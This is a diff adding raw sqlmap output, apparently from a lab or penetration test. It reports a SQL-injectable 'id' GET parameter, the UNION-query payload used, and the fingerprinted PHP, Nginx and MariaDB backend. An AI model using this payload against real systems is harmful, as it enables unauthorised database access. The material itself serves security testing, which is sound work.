@@ -1,0 +1,9 @@
+sqlmap identified the following injection point(s) with a total of 25 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT NULL,CONCAT(0x71716b6271,0x6875426e626a77596270657a565575485473454a424c73444b57646a75446678554f766944705668,0x7176767a71)-- -&Submit=Submit
+---
+web application technology: PHP 8.5.12, Nginx 1.31.6
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
